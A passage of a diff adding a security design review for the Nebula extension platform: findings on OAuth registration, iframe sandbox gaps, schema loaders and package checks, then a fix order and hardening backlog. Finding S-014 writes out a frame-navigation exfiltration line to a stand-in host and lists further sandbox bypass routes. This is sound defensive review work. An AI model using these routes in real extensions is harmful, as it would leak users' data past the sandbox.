+- **Fix**: clients that have never completed a consent expire after 24 h and do not count toward the cap after that; the cap is per source IP range and global with eviction of unused first; the consent page shows the redirect host and "unverified client" in a fixed, shell-styled label, the name is shown as quoted text under it; registration is refused when `Origin` is a browser origin other than the shell's (a web page cannot register clients for its visitors); audit each registration. **Who must redo**: none (MCP clients re-register transparently).
+
+#### S-014 MEDIUM: ADR 0002 sandbox as proposed has holes (design review of the iframe proposal; see ADR 0002 section 15)
+
+Proposal in R41-02 and ADR text ("iframe sandbox, postMessage") is directionally right but, as sketched, leaves these open: (a) widening the shell's `frame-src` to allow the sandbox document without fixing S-001 lets any extension iframe its own same-origin HTML with no CSP, a full CSP bypass; (b) a sandboxed frame can still send data out by navigating itself (`location = "https://x/?" + data`), which `connect-src 'none'` does not stop: the parent's `frame-src` must be exact and the frame must be on a separate site; (c) `postMessage` to an opaque origin needs `targetOrigin "*"`, so the only identity is `event.source` plus a private `MessageChannel` port; origin checks are meaningless; (d) WebRTC and DNS prefetch bypass `connect-src`; (e) a CPU loop in a frame in the same process freezes the shell, so the frame must be on another site for process isolation and must be watched by a heartbeat; (f) a frame can draw a fake login or fake consent dialog inside its panel; (g) without hash pinning a hash is only as good as the server directory (S-007); (h) `allow-same-origin` together with `allow-scripts` removes the sandbox: never. All are closed in ADR 0002 section 15. **Who must redo**: viz pack authors only as in S-008.
+
+### Minors and hardening
+
+| ID | Finding | Fix | Redo |
+|---|---|---|---|
+| S-015 | `optionsSchema` and point schemas compile with a loader that can read `file:` URLs (R41-05, confirmed): existence and format oracle at install, error text may quote content | `UseLoader` that denies every URL, only `nebula://` resources, reject `$id`/`$schema` pointing away | none |
+| S-016 | Unauthenticated `/ext/` reads (S-001) also expose private tenant bundles (secrets baked in by authors) | covered by S-001 item 1 | none |
+| S-017 | Install-time package content is not scanned (hidden files, `.html`, huge or binary files, source maps with secrets, symlinks) | X29.2 rules plus `pkg.Read` refuses symlinks, absolute paths, duplicate entries, files outside `web/` `server/` `manifest` | affected authors rebuild |
+| S-018 | `record()` drops audit errors silently, `viz` update is a read-modify-write under an in-process mutex only (R41-06): two nodes lose a disable; an audit failure hides an action | fail the operation when the audit write fails for sensitive operations; use a transactional update | none |
+| S-019 | A tenant `allow_unsigned` default is true in dev (`DefaultAllowUnsigned`) and a `dev` build config could reach a production binary | the production binary refuses to start with `DefaultAllowUnsigned=true` unless `--dev` | none |
+| S-020 | Page-service guard and capture are shell-level notices a person may miss (`docs/ISOLATION.md` limit); acceptable once S-002 reduces who can ask | keep; add the audit record per call | none |
+| S-021 | Accepted limits in `docs/ISOLATION.md` limits 1 to 8 | Limits 1, 3, 4, 5 go away for third-party code with S-002; limits 2, 6, 7, 8 remain for first-party code; update the page when X30.2 lands | none |
+
+### What was checked and holds
+
+The WASM host is a real capability boundary (SSRF guard at dial time, no redirects, allowlisted hosts and ports, no ambient access). Cookie auth has CSRF double submit plus same-origin check on writes, SameSite=Lax, HttpOnly session, login CSRF defence. OAuth uses authorization code with mandatory S256 PKCE, exact redirect matching (loopback port exception per RFC 8252), no implicit grant, public clients only, and the consent page has `frame-ancestors 'none'`. Signatures are minisign, bound to `id@version` through the trusted comment, bad signatures are never overridden by the unsigned policy, a signed extension cannot update to an unsigned one, downgrades are refused, registry index replay is detected by serial. The shell page is framed by nobody (`X-Frame-Options: DENY`, `frame-ancestors 'none'`), `Referrer-Policy: no-referrer`, COOP same-origin. Asset path traversal is handled (`EvalSymlinks` plus prefix check, only `web/`). Per tenant viz settings and tenant scoping in `viz` hold (pass 41).
+
+---
+
+## 8. Fix order
+
+1. **Now (days)**: S-001 (asset serving: auth, tenant check, headers, type allowlist), S-003 (storage ownership server side), S-009 id clash on every path and owner order, S-005 items 2 and 3 (sticky revocations, mandatory index signature outside `file:`), S-015, S-019. These are core-only changes with no author work except where `.html` or `.svg` files exist. Block ADR 0002 implementation lanes that mount third-party packs in the shell realm (X28.4 and later) until S-008 is in the design (done in this change) and the iframe runtime (X30.2) exists: first-party packs only until then.
+2. **Next (weeks)**: S-002 (frame runtime and bridge, extension-bound tokens, step-up), S-007 (integrity), S-004 (signer pinning and namespaces), S-006, S-005 (rest), S-010, S-012, S-013.
+3. **Then**: minors; the second review pass of the parts not covered (X30.20).
+
+Because S-002 changes the extension runtime, it is a **major version bump of the extension contract** (`engines.ui` and a new `engines.runtime`): authors rebuild once. The release note and the advisory say so; versions built for the old runtime are listed as `legacy` for the deadline in the advisory, then revoked.
+
+## 9. Proposed backlog items
+
+For the coordinator to add under a new heading "X30 Security hardening from the first design review (docs/SECURITY-DESIGN-REVIEW.md)". Order is the fix order above. "Redo" lists who must act.
+
+| Id | Sev | Item | Fix summary | Redo |
+|---|---|---|---|---|
+| X30.1 | blocker | S-001 extension asset serving | Authenticate and tenant-check `/ext/`, `sandbox` CSP and `nosniff` and `CORP` on every response, type allowlist, refuse html/svg/xml at install and serve, never sniff; e2e from section 7 | Authors with html/svg files: rebuild, bump, re-sign; found in a registry: revoke |
+| X30.2 | blocker | S-002 sandboxed runtime and bridge | Separate-site sandbox host (`sbx` origin), frame loader, `MessageChannel` bridge, permission to operationId map in the spec, extension-bound capability tokens, audit `via`, first-party list, legacy compatibility mode with deadline; `engines.runtime` | All third-party extensions: rebuild, bump, re-sign; legacy versions revoked after deadline |
+| X30.3 | blocker | S-002 step-up | WebAuthn (and password fallback in a shell dialog) step-up bound to the operation digest for the sensitive operation list; `x-nebula-step-up: true` in the spec; tests | none (core); API clients must supply step-up for these operations |
+| X30.4 | major | S-003 storage ownership | Server enforces `extId` against token or `kv:read:<id>`; `shared` keys; audit cross-reads; e2e | Extensions reading others' storage: declare permission, bump; rotate secrets stored in tenant scope |
+| X30.5 | major | S-004 signer pinning and namespaces | Pin (id, key), `rotatesTo` statements, `signer_changed` refusal, namespaces in index, key scoping to id patterns, first-party prefixes | Publishers: declare namespace; id squatters: rename and be revoked |
+| X30.6 | major | S-005 revocation model | Ranges, key revocation, `minSafeVersion`, sticky state, signed index mandatory, `revocation.changed` kill switch event and shell unload, advisory feed (`docs/SECURITY-POLICY.md`), `nebula ext advisories`, admin screen | Operators set index keys; registries sign; named authors fix |
+| X30.7 | major | S-006 shell realm and secrets | Freeze platform prototypes, captured copies, secrets display and step-up outside the document, no `sessionStorage` bearer in production | Polyfill authors: remove |
+| X30.8 | major | S-007 integrity | `web.integrity` in manifest and archive signature, import map `integrity`, `nebula ext verify`, periodic directory verify | All extensions: rebuild, bump, re-sign |
+| X30.9 | major | S-008 viz isolation (ADR 0002 section 15) | Frame runtime for packs, remove `impl`, frozen wrappers, register only owned ids, fail closed until frames exist | Viz packs: bridge build, bump, re-sign |
+| X30.10 | major | S-009 one install check | `CheckInstall` on all paths and as `viz.List` backstop, first-party and namespace ownership, revoked never owns, alias rule, Go validator for ids, lengths and paths | Clashing packs: rename |
+| X30.11 | medium | S-010 CSP and Trusted Types | Nonce import map, no inline style, Trusted Types policy, Permissions-Policy, CORP, DNS prefetch off; CSP test in e2e | Authors with inline styles or handlers: rebuild |
+| X30.12 | medium | S-011 attribution of extension text | Quoted attributed notices, no extension text in shell dialog chrome, panel provenance badge | none |
+| X30.13 | medium | S-012 agent surface | Ignore extension `safe`, scope ceiling for agent runs, approvals for tenant-wide writes, guarded dialer for MCP/OIDC/registry fetches, text wrapping and caps | Extensions with `safe` actions: re-declare, bump |
+| X30.14 | medium | S-013 OAuth registration | Expiry of unused clients, per-range caps, consent shows redirect host and unverified label, refuse browser-origin registration, audit | none |
+| X30.15 | minor | S-015 schema loader deny-all | `UseLoader` deny, `nebula://` only | none |
+| X30.16 | minor | S-017 package structure rules | `pkg.Read` refuses symlinks, odd paths, duplicates, files outside allowed roots | Authors rebuild if rejected |
+| X30.17 | minor | S-018 audit failure and transactional updates | Fail sensitive ops on audit failure, transactional viz settings | none |
+| X30.18 | minor | S-019 production refuses dev defaults | Startup check | none |
+| X30.19 | medium | Sandbox e2e suite | Egress canaries (HTTP, DNS, WebRTC, navigation), flood and heartbeat, clickjacking, flags test (`allow-same-origin` absent), hash mismatch, per ADR 0002 section 15 | none |
+| X30.20 | medium | Second review pass | WASM limits, vault, OIDC, connectors, Explorer/Trace/Dashboards, supply chain, deploy | none |
